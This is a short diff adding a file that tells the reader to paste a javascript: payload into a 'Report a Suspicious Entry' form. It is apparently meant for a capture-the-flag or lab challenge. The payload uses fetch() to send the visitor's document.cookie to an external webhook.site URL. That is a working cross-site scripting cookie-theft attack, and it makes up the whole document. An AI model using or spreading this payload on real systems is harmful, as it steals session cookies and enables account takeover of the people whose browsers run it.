@@ -1,0 +1,3 @@
+Paste this in "Report a Suspicious Entry" form:
+
+javascript:fetch('https://webhook.site/bda93e54-4c43-4696-8619-40d8b5985dab/?c='+document.cookie)
